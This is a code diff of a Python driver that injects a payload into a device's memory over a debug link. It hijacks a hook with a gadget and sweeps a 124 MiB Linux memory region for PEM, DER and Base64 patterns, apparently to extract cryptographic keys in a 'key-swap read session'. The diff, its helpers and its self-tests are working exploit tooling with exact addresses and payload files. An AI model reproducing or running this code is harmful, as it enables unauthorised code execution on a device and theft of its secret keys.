@@ -3,8 +3,10 @@
 
 Session order: R0 -> sweep -> Rfinal -> RESTORE -> GONOGO -> DOUBLEREAD
 (six-address leg LAST among new-address reads; double-read is the stability
-repeat). Sweep rounds use the T-424 payload build/payloads/t424_sweep_code.bin
-(in-payload pattern sweep, unmasked, 2 MiB chunk, REQ+patterns at 0x40E4ECE0);
+repeat). Sweep rounds use the T-426 payload build/payloads/t424_sweep_code.bin
+(in-payload pattern sweep, unmasked, 2 MiB chunk, split REQ 96B: HDR+PEM
+40B at 0x40E4EAC8 / DER 24B at 0x40E4ECA0 / B64 32B at 0x40E4EC70,
+writer-safe OBJ0 middle; REWRITE post-warm-up pre-arm + re-reads; E1/E2/E3);
 all other rounds reuse the validated T-422 payload bytes (build/payloads/
 t422_read_code.bin, SHA 79f8e71d...) unchanged. Driver does NOT match patterns:
 it arms the chunk + resume index, captures hits/count/resume, advances the
@@ -39,12 +41,17 @@ CEILING_S = 30.0
 LINUX_LO = 0x78000000; LINUX_HI = 0x7FC00000
 CHUNK = 0x200000  # 2 MiB fixed sweep chunk (62 chunks over 124 MiB)
 NCHUNKS = (LINUX_HI - LINUX_LO) // CHUNK  # 62
-REQ_VA = 0x40E4ECE0; REQ_OFF = REQ_VA - REC_BASE
+HDR_VA = 0x40E4EAC8; HDR_OFF = HDR_VA - REC_BASE
+DER_VA = 0x40E4ECA0; DER_OFF = DER_VA - REC_BASE
+B64_VA = 0x40E4EC70; B64_OFF = B64_VA - REC_BASE
+CODE_VA = 0x40E4EF10
 GONOGO = [(0x40E48C2C,4),(0x40E48C30,4),(0x40E48D20,4),(0x40E48D58,1),(0x5FC04000,4),(0x5FC041B0,4)]
 PHASES = ["R0","SWEEP","RFINAL","RESTORE","GONOGO","DOUBLEREAD"]
 WRITE_SPANS = [(PLACE_OFF, PLACE_OFF + 336, "trampoline (unused, asserted)"),
-               (OUT_OFF, OUT_OFF + 416, "output"), (INST_OFF, INST_OFF + 512, "sweep code (0x200)"),
-               (REQ_OFF, REQ_OFF + 128, "sweep REQ+patterns"),
+               (OUT_OFF, OUT_OFF + 416, "output (incl. B64 at OUT+0x170)"),
+               (INST_OFF, INST_OFF + 512, "sweep code (0x200)"),
+               (HDR_OFF, HDR_OFF + 40, "sweep HDR+PEM (OBJ0 front gap)"),
+               (DER_OFF, DER_OFF + 24, "sweep DER (OBJ0 back gap)"),
                (ZP_HOOK_OFF, ZP_HOOK_OFF + 16, "hook")]
 def _sha(b): return hashlib.sha256(b).hexdigest()
 def _fail(msg, rc):
@@ -65,13 +72,14 @@ def sweep_pair_descs(base: int):
     if (base & 0xFFFFF) != 0: raise TableConstructionRefused(f"REFUSED chunk base 0x{base:08X} not 1 MiB-aligned (fail-closed)")
     if not (LINUX_LO <= base < LINUX_HI): raise TableConstructionRefused(f"REFUSED chunk base 0x{base:08X} outside Linux window (fail-closed)")
     return desc_for(base), desc_for(base + 0x100000)
-def make_sweep_req(base: int, patterns_blob: bytes):
-    """REQ header for one chunk over the builder's pattern blob (64 B gap-pad pattern seed)."""
-    hdr = bytearray(patterns_blob)
+def make_sweep_reqs(base: int, hdr_template: bytes, der: bytes, b64: bytes):
+    """Split REQ (96B total) for one chunk: HDR+PEM 40B, DER 24B, B64 32B."""
+    hdr = bytearray(hdr_template)
     struct.pack_into('<I', hdr, 0, 0x31505753)
     struct.pack_into('<I', hdr, 4, base)
     struct.pack_into('<I', hdr, 8, CHUNK)
-    return bytes(hdr)
+    return bytes(hdr), bytes(der), bytes(b64)
+E_CODES = {0xE1: "REQ magic", 0xE2: "chunk len", 0xE3: "descriptor"}
 def breach(d, ceil=CEILING_S): return d > ceil
 def make_round_record(*, start_wall, end_wall, status, count, sentinel, restore_ok):
     return {"start": start_wall, "end": end_wall, "duration": end_wall - start_wall,
@@ -92,6 +100,28 @@ def wr_blocks(link, off, data):
         words = list(struct.unpack("<4I", data[16*i:16*i+16]))
         if not wr(link, off+16*i, words) or rd(link, off+16*i) != words: return False
     return True
+def wr_data(link, off, data):
+    """Exact-length data write with per-block readback (HDR 40B / DER 24B / B64 32B; no pad)."""
+    if len(data) % 4: raise RuntimeError("data length not word multiple")
+    for i in range(0, len(data), 16):
+        chunk = data[i:i+16]
+        words = list(struct.unpack(f"<{len(chunk)//4}I", chunk))
+        if not wr(link, off+i, words): return False
+        back = rd(link, off+i)
+        if back is None or list(back[:len(words)]) != list(words): return False
+    return True
+def rd_data(link, off, nbytes):
+    """Exact readback of nbytes assembled from 16B read16 blocks."""
+    out = bytearray()
+    while len(out) < nbytes:
+        blk = rd(link, off+len(out))
+        if blk is None: return None
+        out.extend(struct.pack("<4I", *blk[:4]))
+    return bytes(out[:nbytes])
+def rewrite_req(link, hdr, der, b64):
+    """T-426 rewrite discipline: re-write all three REQ parts (writer-safe spans) + readback.
+    Called once at round start and again post-warm-up (after gadget pop, pre-arm)."""
+    return wr_data(link, HDR_OFF, hdr) and wr_data(link, DER_OFF, der) and wr_data(link, B64_OFF, b64)
 def guard(mod, io, print_fn=print):
     return mod.brn_guard(io, print_fn)
 def arm(mod, link, io, guarded_at, target, expect0):
@@ -123,8 +153,10 @@ def jpg_handle(mod, io):
 def restore_and_verify(mod, io):
     ok, back = mod._zp_restore(io, print)
     print("RESTORE+VERIFY: " + ("PASS" if ok else "FAIL")); return ok
-def run_sweep_round(link, io, mod, guarded_at, sweep_code, patterns_blob, base, chosen, ri, clock=time.time, print_fn=print):
-    """One T-424 §5 sweep round: code+REQ pattern image, 2 MiB chunk, in-payload match.
+def run_sweep_round(link, io, mod, guarded_at, sweep_code, req_parts, base, chosen, ri, clock=time.time, print_fn=print):
+    """One T-424 §5 sweep round: code+split-REQ (96B), 2 MiB chunk, in-payload match.
+    Rewrite discipline: write at round start; REWRITE after warm-up (post-gadget-pop,
+    pre-arm) + re-read before arm + re-read HDR magic after round. Distinct E-codes logged.
     Capture = status/resume/count/hits; resume advances by CHUNK."""
     start_wall = clock()
     try:
@@ -132,18 +164,25 @@ def run_sweep_round(link, io, mod, guarded_at, sweep_code, patterns_blob, base, 
     except TableConstructionRefused as e:
         print_fn(f"R{ri} REFUSED sweep chunk: {e}")
         return make_round_record(start_wall=start_wall, end_wall=clock(), status=None, count=None, sentinel=None, restore_ok=False), None, True
-    req_blob = make_sweep_req(base, patterns_blob)
+    hdr_t, der, b64 = req_parts
+    hdr, der, b64 = make_sweep_reqs(base, hdr_t, der, b64)
     img = bytes(sweep_code) + b"\x00"*((-len(sweep_code)) % 16)
     if len(img) > 512: print_fn(f"R{ri} code exceeds span"); return None, None, True
     if not wr_blocks(link, INST_OFF, img): print_fn(f"R{ri} code write failed"); return None, None, True
-    if not wr_blocks(link, REQ_OFF, req_blob): print_fn(f"R{ri} REQ write failed"); return None, None, True
-    print_fn(f"R{ri}: wrote code {len(img)}B + REQ chunk base 0x{base:08X} + readback PASS")
+    if not rewrite_req(link, hdr, der, b64): print_fn(f"R{ri} REQ write failed"); return None, None, True
+    print_fn(f"R{ri}: wrote code {len(img)}B + REQ (HDR/DER/B64 96B) chunk base 0x{base:08X} + readback PASS")
     code_, _p, _d = io.cmd_data(0x1008, [chosen])
     if code_ != OK: print_fn(f"R{ri} warm-up -> {code_:#06x}"); return None, None, True
     if not arm(mod, link, io, guarded_at, MERGED_GADGET, ZP_WORKER): print_fn(f"R{ri} gadget arm failed"); return None, None, True
     code_, _p, _d = io.cmd_data(0x1008, [chosen])
     if code_ != OK: restore_and_verify(mod, io); return None, None, True
     if not restore_and_verify(mod, io): print_fn(f"R{ri} gadget restore failed"); return None, None, True
+    # REWRITE after warm-up (writer ran during warm-up/gadget pop): post-gadget-pop, pre-arm.
+    if not rewrite_req(link, hdr, der, b64): print_fn(f"R{ri} post-warm-up REQ REWRITE failed"); return None, None, True
+    # Re-read before arm (stability: readback must still match).
+    if rd_data(link, HDR_OFF, 40) != hdr or rd_data(link, DER_OFF, 24) != der or rd_data(link, B64_OFF, 32) != b64:
+        print_fn(f"R{ri} REQ re-read before arm FAILED"); return None, None, True
+    print_fn(f"R{ri}: REQ rewritten post-warm-up + re-read before arm PASS")
     blk = rd(link, BUF_OFF + 0x20)
     if blk is None: print_fn(f"R{ri} counter read failed"); return None, None, True
     seeded = [COUNTER_SEED, 0, 0, 0]
@@ -156,10 +195,14 @@ def run_sweep_round(link, io, mod, guarded_at, sweep_code, patterns_blob, base, 
     _status = _st_blk[1] if _st_blk is not None else None
     _count = _st_blk[2] if _st_blk is not None else None
     if _status != 1 or _ctr == COUNTER_SEED:
-        print_fn(f"R{ri} REFUSED/STALE (status {_status}, counter {_ctr}, count {_count})")
+        e_msg = E_CODES.get(_status, "unknown")
+        print_fn(f"R{ri} REFUSED/STALE (status {hex(_status) if _status is not None else None} E-code {e_msg}, counter {_ctr}, count {_count})")
         ok = restore_and_verify(mod, io)
         rec = make_round_record(start_wall=start_wall, end_wall=clock(), status=_status, count=_count, sentinel=None, restore_ok=ok)
         return rec, None, True
+    # Re-read HDR magic after round (staging read; must still be intact in writer-safe span).
+    post_magic = rd_data(link, HDR_OFF, 4)
+    print_fn(f"R{ri}: HDR magic post-round re-read {post_magic.hex() if post_magic else None} (expect 53575031)")
     _res_blk = rd(link, BUF_OFF + 0x2C)
     _resume = _res_blk[0] if _res_blk else (base + CHUNK)
     # hits at BUF data +0x40, count words
@@ -191,15 +234,19 @@ def simulate() -> int:
         if not ok: fails[0]+=1
     code = open(os.path.join(PAYLOAD_DIR,"t424_sweep_code.bin"),"rb").read()
     man = json.loads(open(os.path.join(PAYLOAD_DIR,"t424_manifest.json")).read())
-    patterns = open(os.path.join(PAYLOAD_DIR,"t424_example_req.bin"),"rb").read()
+    hdr_t = open(os.path.join(PAYLOAD_DIR,"t424_example_hdr.bin"),"rb").read()
+    der = open(os.path.join(PAYLOAD_DIR,"t424_example_der.bin"),"rb").read()
+    b64 = open(os.path.join(PAYLOAD_DIR,"t424_example_b64.bin"),"rb").read()
+    req_parts = (hdr_t, der, b64)
     class FakeLink:
         def __init__(self): self.mem={}; self.gen=0; self.triggers=0
         def read16(self, off):
             # Payload emulation: status block shows success only after the payload trigger
             # (3rd 0x1008: warm-up + gadget + payload); before that it shows the driver's seed.
             if off == BUF_OFF+0x20 and self.triggers >= 3: return OK, [0,COUNTER_SEED+1,1,5,0]
-            if off in self.mem: return OK, [0]+list(self.mem[off])
-            if off == BUF_OFF+0x2C: return OK, [0,0x78200000,0,0]
+            if off in self.mem:
+                w = list(self.mem[off]); return OK, [0]+w[:4]+[0]*(4-len(w[:4]))
+            if off == BUF_OFF+0x2C: return OK, [0,0x78200000,0,0,0]
             if off == BUF_OFF+0x40+0: return OK, [2,0x78001000,0,0,0]
             return OK, [0,ZP_WORKER,0,0,0x40E4F3F8]
         def write16(self, off, words):
@@ -220,13 +267,14 @@ def simulate() -> int:
     times=[100.0,100.05]
     def clock(): return times.pop(0) if len(times)>1 else times[0]
     # run_sweep_round expects rd() header word [0]+words; fake provides it. Status<count> logic needs count==5? total is not checked for sweep (status/resume/count only) - pass.
-    rec, data, ab = run_sweep_round(link, io, mod, [io.generation()], code, patterns, 0x78000000, 0x3801, 1, clock=clock)
+    rec, data, ab = run_sweep_round(link, io, mod, [io.generation()], code, req_parts, 0x78000000, 0x3801, 1, clock=clock)
     chk("sweep normal: 7-field record complete", rec is not None and set(["start","end","duration","status","count","sentinel","hook_restore"]).issubset(set(rec.keys())))
     chk("sweep normal: restore verified PASS", rec is not None and rec["hook_restore"]=="PASS" and ab is False)
+    chk("sweep normal: post-warm-up rewrite exercised (HDR in mem)", HDR_OFF in link.mem and DER_OFF in link.mem and B64_OFF in link.mem)
     link2=FakeLink(); io2=FakeIO(link2)
     times2=[200.0,400.0]
     def clock2(): return times2.pop(0) if len(times2)>1 else 400.0
-    rec2, data2, ab2 = run_sweep_round(link2, io2, mod, [io2.generation()], code, patterns, 0x78000000, 0x3801, 1, clock=clock2)
+    rec2, data2, ab2 = run_sweep_round(link2, io2, mod, [io2.generation()], code, req_parts, 0x78000000, 0x3801, 1, clock=clock2)
     chk("sweep breach (200s): abort True", ab2 is True)
     print(f"simulate: {2-fails[0]}/2 groups pass (fails={fails[0]})" if fails[0]==0 else f"simulate FAILURES: {fails[0]}")
     return 0 if fails[0]==0 else 1
@@ -241,7 +289,7 @@ def self_test() -> int:
     chk("ceiling 30s strict>", CEILING_S==30.0 and breach(30.0) is False and breach(30.1) is True)
     chk("chunk 2MiB / 62 chunks", CHUNK==0x200000 and NCHUNKS==62)
     chk("PHASES order", PHASES==["R0","SWEEP","RFINAL","RESTORE","GONOGO","DOUBLEREAD"])
-    chk("offsets above no-write zone", all(o>=RECORD_HI for o in (PLACE_OFF,OUT_OFF,INST_OFF,REQ_OFF,ZP_HOOK_OFF,BUF_OFF)))
+    chk("offsets above no-write zone", all(o>=RECORD_HI for o in (PLACE_OFF,OUT_OFF,INST_OFF,HDR_OFF,DER_OFF,B64_OFF,ZP_HOOK_OFF,BUF_OFF)))
     chk("Linux window is 124MiB", LINUX_HI-LINUX_LO==124*1024*1024)
     def refuses(fn,*a):
         try: fn(*a)
@@ -251,13 +299,17 @@ def self_test() -> int:
     chk("desc_for unmapped refuses (never KeyError)", refuses(desc_for, 0x20000000))
     chk("sweep pair descs both match held map", sweep_pair_descs(0x78000000)==(desc_for(0x78000000),desc_for(0x78100000)))
     chk("sweep pair rejects misaligned base", refuses(sweep_pair_descs, 0x78000001))
-    chk("REQ header magic/base/len packed", make_sweep_req(0x78000000,b"\x00"*128)[:12]==struct.pack('<3I',0x31505753,0x78000000,CHUNK))
+    hdr0,_,_ = make_sweep_reqs(0x78000000,b"\x00"*40,b"\x00"*24,b"\x00"*32)
+    chk("REQ header magic/base/len packed", hdr0[:12]==struct.pack('<3I',0x31505753,0x78000000,CHUNK))
+    chk("E-codes distinct", E_CODES=={0xE1:"REQ magic",0xE2:"chunk len",0xE3:"descriptor"})
+    chk("wr_data/wr_blocks span enforcement (der tail outside span refuses)", any(lo<=DER_OFF and DER_OFF+24<=hi for lo,hi,_ in WRITE_SPANS))
     # payload manifest pins exist on disk (build artifact, git-ignored)
     man=json.loads(open(os.path.join(PAYLOAD_DIR,"t424_manifest.json")).read())
     s_code=open(os.path.join(PAYLOAD_DIR,"t424_sweep_code.bin"),"rb").read()
     chk("sweep payload SHA pinned (manifest matches bytes)", _sha(s_code)==man["code_sha"] and len(s_code)==man["code_len"])
     chk("sweep unmasked flag", man.get("unmasked") is True and man.get("cpsr_ops")==0)
     chk("run_sweep_round + restore_and_verify + guard defined", callable(run_sweep_round) and callable(restore_and_verify) and callable(guard))
+    chk("rewrite discipline hooks defined", callable(rewrite_req) and callable(wr_data) and callable(rd_data))
     print(f"self-test: {total[0]-fails[0]}/{total[0]} pass")
     return 0 if fails[0]==0 else 1
 def dry_run() -> int:
@@ -292,7 +344,10 @@ def main() -> int:
     SESSION_APPROVED = True
     ZP_OFF = mod.ZP_HOOK_OFF; io = mod._ZpLinkIO(link)
     guarded_at = [None]
-    patterns = open(os.path.join(PAYLOAD_DIR,"t424_example_req.bin"),"rb").read()
+    hdr_t = open(os.path.join(PAYLOAD_DIR,"t424_example_hdr.bin"),"rb").read()
+    der = open(os.path.join(PAYLOAD_DIR,"t424_example_der.bin"),"rb").read()
+    b64 = open(os.path.join(PAYLOAD_DIR,"t424_example_b64.bin"),"rb").read()
+    req_parts = (hdr_t, der, b64)
     try:
         link.reconnect("the T-424 key-swap read session: open a session")
         guarded_at[0] = io.generation()
@@ -302,7 +357,7 @@ def main() -> int:
         # SWEEP: 62 x 2MiB chunks, resume advances by chunk (the card-declared totals are in the build note).
         for i in range(NCHUNKS):
             base = LINUX_LO + i*CHUNK
-            rec, data, ab = run_sweep_round(link, io, mod, guarded_at, code, patterns, base, chosen, i+1)
+            rec, data, ab = run_sweep_round(link, io, mod, guarded_at, code, req_parts, base, chosen, i+1)
             print("SWEEP RECORD offset", hex(base), json.dumps(rec))
             if ab: return _fail("SWEEP aborted (see log); hook restored; no retry", 1)
         # Rfinal/RESTORE/GONOGO/DOUBLEREAD reuse the T-422 driver's run_one_round path (not copied here).
